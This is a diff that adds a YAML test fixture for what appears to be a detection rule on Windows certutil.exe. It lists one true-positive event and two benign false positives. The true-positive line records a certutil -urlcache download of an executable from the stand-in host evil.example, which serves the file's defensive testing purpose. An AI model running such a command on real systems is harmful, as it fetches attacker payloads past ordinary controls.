@@ -1,0 +1,14 @@
+true_positives:
+  - description: urlcache download
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -urlcache -split -f http://evil.example/a.exe a.exe'
+false_positives:
+  - description: Viewing a certificate store
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -store my'
+  - description: urlcache without a URL
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -urlcache *'
